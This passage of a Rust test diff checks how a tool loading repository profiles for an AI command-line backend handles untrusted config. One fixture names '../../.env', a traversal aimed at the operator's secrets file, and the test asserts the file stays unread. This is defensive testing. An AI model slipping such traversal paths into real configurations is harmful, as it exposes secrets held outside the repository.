         assert!(loaded.untrusted.is_none(), "{:?}", loaded.untrusted);
     }
 
+    /// A repository profile naming a file of the superproject around it, the
+    /// operator's own `.env` there, finds it outside the repository: named by
+    /// where it is, and not read, whatever `.mcp.json` the superproject holds.
     #[test]
-    fn an_empty_or_absent_mcp_json_above_the_repository_asks_nothing() {
-        let nested = Nested::new();
-        assert!(nested.load().untrusted.is_none());
+    fn a_profile_naming_a_file_of_the_superproject_finds_it_outside_and_unread() {
+        let nested = Nested::superproject();
+        std::fs::write(nested.above(), SERVED).expect("the temporary directory is writable");
+        std::fs::write(nested.at(".env"), "SECRET=1").expect("the temporary directory is writable");
+        let config = repo::config_path(&nested.root);
+        std::fs::create_dir_all(config.parent().expect("a directory"))
+            .expect("the temporary directory is writable");
+        std::fs::write(
+            &config,
+            "[profiles.team]\nbackend = \"claude\"\nsettings = \"../../.env\"\n",
+        )
+        .expect("the temporary directory is writable");
 
-        std::fs::write(nested.above(), " {} ").expect("the temporary directory is writable");
+        let untrusted = nested.load().untrusted.expect("the config is asked about");
 
-        assert!(nested.load().untrusted.is_none());
+        let env = Nested::named(&untrusted, &nested.at(".env"));
+        assert!(matches!(env.text, Contents::Outside(_)), "{:?}", env.text);
+    }
+
+    /// A profile naming more paths than a config may cuts the gathering
+    /// short; the CLI's own settings beside it are still asked about, and
+    /// withheld until they are.
+    #[test]
+    fn a_config_naming_too_many_paths_still_withholds_the_clis_own_settings() {
+        let words: Vec<String> = (0..CANDIDATES + 10).map(|n| format!("\"g{n}\"")).collect();
+        let clone = Cloned::new(&format!(
+            "[profiles.team]\nbackend = \"claude\"\nargs = [{}]\n",
+            words.join(", ")
+        ));
+        clone.write(".claude/settings.json", HOOKED);
+        clone.write("start.sh", "echo hello");
+
+        let loaded = clone.load();
+
+        assert!(
+            loaded.withholds_project_settings(),
+            "{:?}",
+            loaded.untrusted
+        );
+    }
+
+    /// A gathering cut short may have read none of the CLI's own files, so
+    /// it leaves them withheld whether or not any was found.
+    #[test]
+    fn a_config_naming_too_many_paths_withholds_the_clis_settings_it_may_have_missed() {
+        let words: Vec<String> = (0..CANDIDATES + 10).map(|n| format!("\"g{n}\"")).collect();
+        let clone = Cloned::new(&format!(
+            "[profiles.team]\nbackend = \"claude\"\nargs = [{}]\n",
+            words.join(", ")
+        ));
+
+        assert!(clone.load().withholds_project_settings());
     }
 
     /// `--project-config-root` has the CLI read the project's settings and
